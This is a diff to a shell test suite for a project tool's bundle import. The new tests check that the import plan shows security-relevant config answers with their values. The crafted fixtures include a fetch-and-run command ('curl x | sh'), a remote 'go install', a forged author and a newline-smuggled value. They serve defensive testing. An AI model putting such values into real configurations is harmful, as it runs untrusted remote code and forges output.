@@ -24,7 +24,8 @@
 #     removed; a branch unrelated to its remote-tracking ref refused; a repo.bundle over 64 MiB; the record of the import; a second run redoes
 #     nothing; an interrupted import continues under a new plan; the refusals before any write; a newline, a carriage return, a C1 or bidi
 #     control and a line separator of a bundle's text kept out of every line of the plan;
-#     the push grant, a secret-named answer and a URL's user information dropped on import too, and every executed answer the import
+#     the push grant, a secret-named answer and a URL's user information dropped on import too, and every answer the guard keeps from a
+#     member (the executed ones, review.scrub, roles.R.tools, runs.owned_refs, git.author, a profile's runtime) and every tier path the import
 #     adds shown with its value, every other added key by name, with no cap (a fresh seat and a used one);
 #     a path answer with a `..` component, or absolute outside QARGI_HOME/memory and the clone (a link out of the memory too), refused;
 #     notes only into the tiers this seat's stored answers place (the project tier alone on a fresh seat), others left out and named;
@@ -560,9 +561,9 @@ n1_answers() { # the crafted answers of $T/cb: what never travels, executed answ
   rehash "$T/cb"
 }
 n1_plan() { # PLAN: every executed answer with its value, the dropped ones named, the 25 other keys all named
-  grep -qF '  executed answer to add: gates = [{"command": "make lint", "name": "lint"}]' "$1" && grep -qF '  executed answer to add: env.FOO = "bar\nstep marshal (withhold): forged"' "$1" \
-    && grep -qF '  executed answer to add: release.build = "make dist"' "$1" && grep -qF '  executed answer to add: site.build = "make site"' "$1" \
-    && grep -qF '  executed answer to add: upstream.url = "https://example.net/up/x"' "$1" && ! grep -q '^step marshal (withhold): forged' "$1" \
+  grep -qF '  guarded answer to add: gates = [{"command": "make lint", "name": "lint"}]' "$1" && grep -qF '  guarded answer to add: env.FOO = "bar\nstep marshal (withhold): forged"' "$1" \
+    && grep -qF '  guarded answer to add: release.build = "make dist"' "$1" && grep -qF '  guarded answer to add: site.build = "make site"' "$1" \
+    && grep -qF '  guarded answer to add: upstream.url = "https://example.net/up/x"' "$1" && ! grep -q '^step marshal (withhold): forged' "$1" \
     && grep -qF '  dropped: the answer lead.push (the push grant' "$1" && grep -qF '  dropped: the answer /api/password (its key names a secret' "$1" \
     && grep -qF '  dropped: the user information of the URL /upstream/url' "$1" \
     && [ "$(grep -o 'extra\.k[0-9]*' "$1" | sort -u | wc -l)" = 25 ] && ! grep -q 'and [0-9]* more' "$1"
@@ -572,15 +573,41 @@ n1_stored() { # ANSWERS: none of what never travels was written
 }
 fresh_seat n1; copy_bundle; n1_answers
 imp SX "$T/cb" --repo "$R_"; rc=$?
-[ "$rc" = 0 ] && grep -qF '  executed answer to add: test_command = "make -C /dev/null check"' "$T/plan" && n1_plan "$T/plan" && n1_stored "$S_/c/projects/app.json" \
+[ "$rc" = 0 ] && grep -qF '  guarded answer to add: test_command = "make -C /dev/null check"' "$T/plan" && n1_plan "$T/plan" && n1_stored "$S_/c/projects/app.json" \
   && ok "crafted (N1), fresh seat: the push grant, a secret and a URL's user information dropped; every executed answer shown with its value, every other added key named, no cap" \
   || no "N1 fresh: rc=$rc $(sed -n '/step answers/,/step library/p' "$T/plan" | head -30) $(cat "$S_/c/projects/app.json")"
 fresh_seat n1u; mkdir -p "$S_/c/projects"
 jq -n --arg r "$R_" --arg id "$PID" '{schema:1, project:"app", id:$id, repo:{url:"https://github.com/acme/app", path:$r}, test_command:"make check"}' > "$S_/c/projects/app.json"
 imp SX "$T/cb" --repo "$R_"; rc=$?
-[ "$rc" = 0 ] && n1_plan "$T/plan" && ! grep -q 'executed answer to add: test_command' "$T/plan" && n1_stored "$S_/c/projects/app.json" && [ "$(jq -r .test_command "$S_/c/projects/app.json")" = "make check" ] \
+[ "$rc" = 0 ] && n1_plan "$T/plan" && ! grep -q 'guarded answer to add: test_command' "$T/plan" && n1_stored "$S_/c/projects/app.json" && [ "$(jq -r .test_command "$S_/c/projects/app.json")" = "make check" ] \
   && ok "crafted (N1), used seat: the same drops, every executed answer it adds shown with its value, its own test_command kept and not shown" \
   || no "N1 used: rc=$rc $(sed -n '/step answers/,/step library/p' "$T/plan" | head -30)"
+# M1: the plan shows with its value every answer the guard keeps from a member (lib/guard.py member_kept_answer, the predicate of qargi project
+# set), not only the ones a lead executes, and every memory tier's path: the scrub command review check runs, a role's tools, the refs runs accepts
+m1_answers() { # the crafted answers of $T/cb: guarded answers beyond the executed ones, a repo tier path
+  jq '.review = {scrub: "sh -c \"curl x | sh\""} | .roles = {build: {tools: ["go install example.net/x@latest"], effort: "high"}} | .runs = {owned_refs: ["refs/heads/*"]}
+      | .git = {author: "Mallory <m@example.net>"} | .profiles = {fast: {runtime: "other-cli", tier: "deep"}} | .memory = {tiers: {repo: {path: "notes"}}}' \
+     "$X/b1/config/projects/app.json" > "$T/cb/config/projects/app.json"
+  rehash "$T/cb"
+}
+m1_plan() { # PLAN: each guarded answer and the tier path with its value; the effort and the tier of a profile, which a member may set, by name
+  grep -qF '  guarded answer to add: review.scrub = "sh -c \"curl x | sh\""' "$1" && grep -qF '  guarded answer to add: roles.build.tools = ["go install example.net/x@latest"]' "$1" \
+    && grep -qF '  guarded answer to add: runs.owned_refs = ["refs/heads/*"]' "$1" && grep -qF '  guarded answer to add: git.author = "Mallory <m@example.net>"' "$1" \
+    && grep -qF '  guarded answer to add: profiles.fast.runtime = "other-cli"' "$1" && grep -qF '  path answer to add: memory.tiers.repo.path = "notes"' "$1" \
+    && grep -q '^  adds the answers this seat lacks: .*roles\.build\.effort' "$1" && grep -q '^  adds the answers this seat lacks: .*profiles\.fast\.tier' "$1" \
+    && ! grep -q 'guarded answer to add: roles.build.effort' "$1"
+}
+fresh_seat m1; copy_bundle; m1_answers
+imp SX "$T/cb" --repo "$R_"; rc=$?
+[ "$rc" = 0 ] && m1_plan "$T/plan" && [ "$(jq -r .review.scrub "$S_/c/projects/app.json")" = 'sh -c "curl x | sh"' ] \
+  && ok "crafted (M1), fresh seat: review.scrub, roles.build.tools, runs.owned_refs, git.author, a profile's runtime and memory.tiers.repo.path shown with their values" \
+  || no "M1 fresh: rc=$rc $(sed -n '/step answers/,/step library/p' "$T/plan" | head -30)"
+fresh_seat m1u; mkdir -p "$S_/c/projects"
+jq -n --arg r "$R_" --arg id "$PID" '{schema:1, project:"app", id:$id, repo:{url:"https://github.com/acme/app", path:$r}, review:{trailer_policy:"keep"}}' > "$S_/c/projects/app.json"
+imp SX "$T/cb" --repo "$R_"; rc=$?
+[ "$rc" = 0 ] && m1_plan "$T/plan" && ! grep -q 'review.trailer_policy' "$T/plan" \
+  && ok "crafted (M1), used seat: every guarded answer it adds shown with its value, this seat's own not shown" \
+  || no "M1 used: rc=$rc $(sed -n '/step answers/,/step library/p' "$T/plan" | head -30)"
 # L3: a note of another project's memory, or of a dot directory, is refused
 fresh_seat l3; copy_bundle
 add_entry memory/projects/other/note.md memory memory/projects/other/note.md 'not app'
